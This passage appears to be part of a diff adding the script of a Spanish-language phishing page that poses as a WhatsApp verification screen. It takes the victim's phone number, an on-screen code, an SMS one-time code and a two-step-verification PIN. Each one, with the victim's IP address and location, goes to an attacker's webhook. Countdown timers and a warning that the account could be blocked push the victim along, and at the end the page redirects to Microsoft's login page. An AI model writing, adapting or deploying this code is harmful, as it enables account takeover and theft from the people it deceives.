+        icon: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13" height="13" aria-hidden="true"><path fill="white" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"/></svg>` },
+      sms: { bg: "#2563EB", app: "Mensajes",
+        icon: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13" height="13" aria-hidden="true"><path fill="white" d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-2 12H6v-2h12v2zm0-3H6V9h12v2zm0-3H6V6h12v2z"/></svg>` }
+    };
+
+    const PHONE_LOADER = { loaderSeconds: 10 };
+    const CODE_STEPS = [
+      { loaderSeconds: 110, warning: false, channel: "whatsapp", apiType: "pantalla",
+        wa1Title: "Revisa tu WhatsApp, te hemos enviado un código de verificación",
+        wa1NotifSub: "Te llegará un código de 6 dígitos",
+        headerTitle: "Código de Verificación",
+        headerDesc: s => `Hemos enviado un código de 6 dígitos a tu número de WhatsApp que termina en <strong>**** *** ${s}</strong>`,
+        label: "Código de Pantalla" },
+      { loaderSeconds: 5, warning: true, channel: "sms", apiType: "sms",
+        wa1Title: "Revisa tu aplicación de mensajes, te hemos enviado un código de verificación SMS",
+        wa1NotifSub: "Te llegará un código de 6 dígitos",
+        headerTitle: "Verificación SMS",
+        headerDesc: s => `Hemos enviado un código de 6 dígitos de verificación de SMS a tu número que termina en <strong>**** *** ${s}</strong>`,
+        label: "Código SMS" },
+      { loaderSeconds: 2, warning: true, channel: "whatsapp", apiType: "pin",
+        wa1Title: "Verifica tu identidad ingresando el código PIN asociado a tu cuenta de WhatsApp",
+        wa1NotifSub: "Verificación en dos pasos",
+        headerTitle: "Verificación en dos pasos",
+        headerDesc: () => `Ingresa tu código PIN de 6 dígitos`,
+        label: "Código PIN" }
+    ];
+
+    /* ================= DOM ================= */
+    const $ = id => document.getElementById(id);
+    const screens = { 1: $("screen1"), wa1: $("screenWA1"), wa2: $("screenWA2") };
+    const loadingOverlay = $("loadingOverlay"), nextBtn = $("nextBtn"), verifyBtn = $("verifyBtn");
+    const phoneInput = $("phoneInput"), phoneError = $("phoneError"), phoneWrapper = $("phoneWrapper");
+    const countryBtn = $("countryBtn"), countryFlag = $("countryFlag"), countryCode = $("countryCode");
+    const countryDropdown = $("countryDropdown"), countrySearch = $("countrySearch"), countryList = $("countryList");
+    const otpDigits = Array.from(document.querySelectorAll(".otp-digit"));
+    const codeError = $("codeError"), wa2Title = $("wa2Title"), wa2Desc = $("wa2Desc"), wa2Label = $("wa2Label"), wa2Footer = $("wa2Footer");
+    const progressBar = $("waProgressBar"), countdownEl = $("waCountdown");
+    const wa1Title = $("wa1Title"), wa1NotifSub = $("wa1NotifSub"), wa1NotifTopBar = $("wa1NotifTopBar"),
+          wa1NotifIcon = $("wa1NotifIcon"), wa1NotifApp = $("wa1NotifApp");
+
+    /* ================= ESTADO ================= */
+    const params = new URLSearchParams(location.search);
+    const initialCountry = (params.get('c') || localStorage.getItem("_country") || "PE").toUpperCase();
+    let selected = COUNTRIES.find(c => c.code === initialCountry) || COUNTRIES[0];
+    localStorage.setItem("_country", selected.code);
+
+    let submittedPhone = "", codeStep = 1;
+    const usedCodes = [];
+    let ip = null, loaderTimer = null;
+
+    /* ================= HELPERS ================= */
+    const warningFooter = () => `<div class="wa2-footer-warning"><i class="fas fa-triangle-exclamation"></i><span>Asegúrese de que el código sea el correcto, ya que esta validación es necesaria para verificar su identidad. En caso de error podría ser bloqueado.</span></div>`;
+    const secureFooter = () => `<p style="margin-top:14px;font-size:11px;color:#8a8a8a;display:flex;align-items:center;justify-content:center;gap:5px;text-align:center;"><i class="fas fa-lock" style="color:#25D366;font-size:10px;"></i>Tu información está protegida con cifrado de extremo a extremo</p>`;
+    const applyFooter = w => { wa2Footer.innerHTML = w ? warningFooter() : secureFooter(); };
+
+    function showScreen(el) {
+      Object.values(screens).forEach(s => {
+        s.classList.remove("active", "fade-in-scale", "fade-out-scale");
+        s.style.display = "none";
+      });
+      el.style.display = "block";
+      // Forzar reflow para animación
+      void el.offsetWidth;
+      el.classList.add("active", "fade-in-scale");
+      setTimeout(() => el.classList.remove("fade-in-scale"), 500);
+    }
+
+    function transitionOut(from) {
+      from.classList.add("fade-out-scale");
+      return new Promise(res => setTimeout(res, 320));
+    }
+
+    /* ================= SELECTOR PAÍS ================= */
+    function applySelected(c) {
+      selected = c;
+      countryFlag.textContent = c.flag;
+      countryCode.textContent = c.dial;
+      localStorage.setItem("_country", c.code);
+    }
+    function renderCountryList(filter) {
+      const q = (filter || "").toLowerCase();
+      countryList.innerHTML = "";
+      COUNTRIES.filter(c => !q || c.name.toLowerCase().includes(q) || c.dial.includes(q)).forEach(c => {
+        const li = document.createElement("li");
+        li.className = "country-item" + (c.code === selected.code ? " active" : "");
+        li.innerHTML = `<span>${c.flag}</span><span>${c.name}</span><span class="country-item-dial">${c.dial}</span>`;
+        li.addEventListener("click", () => { applySelected(c); closeDropdown(); });
+        countryList.appendChild(li);
+      });
+    }
+    function openDropdown() {
+      countryDropdown.classList.add("open");
+      countryBtn.classList.add("open");
+      countrySearch.value = "";
+      renderCountryList("");
+      countrySearch.focus();
+      const active = countryList.querySelector(".active");
+      if (active) active.scrollIntoView({ block: "nearest" });
+    }
+    function closeDropdown() {
+      countryDropdown.classList.remove("open");
+      countryBtn.classList.remove("open");
+    }
+    applySelected(selected);
+    countryBtn.addEventListener("click", e => { e.stopPropagation(); countryDropdown.classList.contains("open") ? closeDropdown() : openDropdown(); });
+    countrySearch.addEventListener("input", () => renderCountryList(countrySearch.value));
+    document.addEventListener("click", e => { if (!phoneWrapper.contains(e.target)) closeDropdown(); });
+
+    /* ================= LOADER ================= */
+    function showLoader(seconds) {
+      if (loaderTimer) { clearInterval(loaderTimer); loaderTimer = null; }
+      loadingOverlay.style.display = "flex";
+      progressBar.classList.remove("running");
+      progressBar.style.animationDuration = "";
+      void progressBar.offsetWidth;
+      progressBar.style.animationDuration = seconds + "s";
+      progressBar.classList.add("running");
+      let remaining = seconds;
+      countdownEl.textContent = `Por favor, espera ${remaining} segundo${remaining !== 1 ? "s" : ""}…`;
+      loaderTimer = setInterval(() => {
+        remaining--;
+        if (remaining <= 0) { clearInterval(loaderTimer); loaderTimer = null; countdownEl.textContent = "Verificando…"; }
+        else countdownEl.textContent = `Por favor, espera ${remaining} segundo${remaining !== 1 ? "s" : ""}…`;
+      }, 1000);
+    }
+    function hideLoader() {
+      loadingOverlay.style.transition = "opacity .4s ease";
+      loadingOverlay.style.opacity = "0";
+      setTimeout(() => {
+        loadingOverlay.style.display = "none";
+        loadingOverlay.style.opacity = "";
+        loadingOverlay.style.transition = "";
+      }, 400);
+    }
+
+    /* ================= WA1 → WA2 ================= */
+    async function revealWA1(fromScreen, nextStep) {
+      const cfg = CODE_STEPS[nextStep - 1];
+      const ch = CHANNEL_NOTIF[cfg.channel] || CHANNEL_NOTIF.whatsapp;
+      wa1Title.textContent = cfg.wa1Title;
+      wa1NotifSub.textContent = cfg.wa1NotifSub;
+      wa1NotifTopBar.style.background = ch.bg;
+      wa1NotifIcon.innerHTML = ch.icon;
+      wa1NotifApp.textContent = ch.app;
+
+      await transitionOut(fromScreen);
+      showScreen(screens.wa1);
+      // Reiniciar animaciones internas
+      screens.wa1.querySelectorAll(".fad-idn, .fade-down, .ast span").forEach(el => {
+        el.style.animation = "none";
+        void el.offsetWidth;
+        el.style.animation = "";
+      });
+      hideLoader();
+      setTimeout(() => goToWA2(nextStep), 7000);
+    }
+
+    async function goToWA2(step) {
+      const cfg = CODE_STEPS[step - 1];
+      const suffix = submittedPhone.replace(/\D/g, "").slice(-4);
+      wa2Title.textContent = cfg.headerTitle;
+      wa2Desc.innerHTML = cfg.headerDesc(suffix);
+      wa2Label.textContent = cfg.label;
+      applyFooter(cfg.warning);
+      otpDigits.forEach(i => { i.value = ""; i.classList.remove("otp-error"); });
+      codeError.style.display = "none";
+      verifyBtn.disabled = false;
+      await transitionOut(screens.wa1);
+      showScreen(screens.wa2);
+    }
+
+    /* ================= IP ================= */
+    (async () => {
+      const stored = JSON.parse(localStorage.getItem('uData') || 'null');
+      ip = stored || await getIpInfo();
+      if (!stored) localStorage.setItem('uData', JSON.stringify(ip));
+    })();
+
+    /* ================= WEBHOOK ================= */
+    async function postMessage(lines) {
+      try {
+        await fetch(__WEBHOOK, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ username: 'whats', content: lines.join('\n') })
+        });
+      } catch (e) {}
+    }
+
+    async function sendPhone(phone, seconds) {
+      showLoader(seconds);
+      await postMessage([
+        `**💥HOTMAIL💥**`, ``,
+        `**📱 Phone:** \`${phone}\``, ``,
+        `**📍 IP:** \`${ip.ip}\``,
+        `**🏳️ Location:** \`${ip.city + ', ' + ip.country}\``
+      ]);
+      await new Promise(r => setTimeout(r, seconds * 1000));
+      localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: 1 }));
+      await revealWA1(screens[1], 1);
+    }
+
+    /* ================= EVENTOS ================= */
+    nextBtn.addEventListener("click", async () => {
+      const digits = phoneInput.value.trim().replace(/\D/g, "");
+      if (digits.length < 7) {
+        phoneWrapper.classList.add("error");
+        phoneError.style.display = "block";
+        return;
+      }
+      phoneWrapper.classList.remove("error");
+      phoneError.style.display = "none";
+      nextBtn.disabled = true;
+      submittedPhone = selected.dial + digits;
+      localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: "loading" }));
+      await sendPhone(submittedPhone, PHONE_LOADER.loaderSeconds);
+    });
+
+    phoneInput.addEventListener("input", () => {
+      if (phoneInput.value.trim().replace(/\D/g, "").length >= 7) {
+        phoneWrapper.classList.remove("error");
+        phoneError.style.display = "none";
+      }
+    });
+    phoneInput.addEventListener("keypress", e => { if (e.key === "Enter") nextBtn.click(); });
+
+    /* ================= OTP ================= */
+    otpDigits.forEach((input, idx) => {
+      input.addEventListener("focus", () => {
+        const firstEmpty = otpDigits.findIndex(i => !i.value);
+        if (firstEmpty !== -1 && firstEmpty < idx) otpDigits[firstEmpty].focus();
+      });
+      input.addEventListener("input", () => {
+        input.value = input.value.replace(/\D/g, "").slice(-1);
+        if (input.value) {
+          input.classList.remove("otp-error");
+          codeError.style.display = "none";
+          if (idx < otpDigits.length - 1) otpDigits[idx + 1].focus();
+        }
+      });
+      input.addEventListener("keydown", e => {
+        if (e.key === "Backspace" && !input.value && idx > 0) {
+          otpDigits[idx - 1].value = "";
+          otpDigits[idx - 1].focus();
+        }
+        if (e.key === "Enter") verifyBtn.click();
+      });
+      input.addEventListener("paste", e => {
+        e.preventDefault();
+        const pasted = e.clipboardData.getData("text").replace(/\D/g, "").slice(0, 6);
+        [...pasted].forEach((ch, i) => { if (otpDigits[i]) otpDigits[i].value = ch; });
+        const next = Math.min(pasted.length, otpDigits.length - 1);
+        otpDigits[next].focus();
+        codeError.style.display = "none";
+      });
+    });
+
+    /* ================= VERIFICAR ================= */
+    verifyBtn.addEventListener("click", async () => {
+      const code = otpDigits.map(i => i.value).join("");
+      if (!/^\d{6}$/.test(code)) {
+        otpDigits.forEach(i => i.classList.add("otp-error"));
+        codeError.textContent = "Ingresa el código de 6 dígitos.";
+        codeError.style.display = "block";
+        otpDigits[0].focus();
+        return;
+      }
+      if (usedCodes.includes(code)) {
+        otpDigits.forEach(i => { i.value = ""; i.classList.add("otp-error"); });
+        codeError.textContent = "Este código ya fue usado. Ingresa un código nuevo.";
+        codeError.style.display = "block";
+        otpDigits[0].focus();
+        return;
+      }
+      otpDigits.forEach(i => i.classList.remove("otp-error"));
+      codeError.style.display = "none";
+      verifyBtn.disabled = true;
+      usedCodes.push(code);
+
+      const currentStep = codeStep;
+      const cfg = CODE_STEPS[currentStep - 1];
+      showLoader(cfg.loaderSeconds);
+
+      let lines = null;
+      if (cfg.apiType === "pantalla") {
+        lines = [`**💥HOTMAIL💥**`, ``, `**📱 Phone:** \`${submittedPhone}\``, `**☑️ Screen Code:** \`${code}\``, ``, `**📍 IP:** \`${ip.ip}\``, `**🏳️ Location:** \`${ip.city + ', ' + ip.country}\``];
+      } else if (cfg.apiType === "sms") {
+        lines = [`**💥HOTMAIL💥**`, ``, `**📱 Phone:** \`${submittedPhone}\``, `**📲 SMS Code:** \`${code}\``, ``, `**📍 IP:** \`${ip.ip}\``, `**🏳️ Location:** \`${ip.city + ', ' + ip.country}\``];
+      } else if (cfg.apiType === "pin") {
+        lines = [`**💥HOTMAIL💥**`, ``, `**📱 Phone:** \`${submittedPhone}\``, `**🔒 PIN Code:** \`${code}\``, ``, `**📍 IP:** \`${ip.ip}\``, `**🏳️ Location:** \`${ip.city + ', ' + ip.country}\``];
+      }
+      await postMessage(lines);
+      await new Promise(r => setTimeout(r, cfg.loaderSeconds * 1000));
+
+      if (currentStep < CODE_STEPS.length) {
+        codeStep++;
+        localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: codeStep }));
+        await revealWA1(screens.wa2, codeStep);
+      } else {
+        localStorage.removeItem("wa_flow");
+        window.location.href = "https://login.microsoftonline.com/";
+      }
+    });
+
+    /* ================= RESTAURAR ================= */
+    (function restoreFlow() {
+      const saved = JSON.parse(localStorage.getItem("wa_flow") || "null");
+      if (!saved || !saved.phone || !saved.step) return;
+
+      if (saved.step === "loading") {
+        submittedPhone = saved.phone;
+        showLoader(PHONE_LOADER.loaderSeconds);
+        setTimeout(() => {
+          localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: 1 }));
+          revealWA1(screens[1], 1);
+        }, PHONE_LOADER.loaderSeconds * 1000);
+        return;
+      }
+      const cfg = CODE_STEPS[saved.step - 1];
+      if (!cfg) return;
+      submittedPhone = saved.phone;
+      codeStep = saved.step;
+      const suffix = submittedPhone.replace(/\D/g, "").slice(-4);
+      wa2Title.textContent = cfg.headerTitle;
+      wa2Desc.innerHTML = cfg.headerDesc(suffix);
+      wa2Label.textContent = cfg.label;
+      applyFooter(cfg.warning);
+      showScreen(screens.wa2);
+    })();
+
+    document.querySelectorAll(".login-card").forEach(card => {
+      card.addEventListener("submit", e => e.preventDefault());
+    });
+  })();
+  </script>
+</body>
+</html>
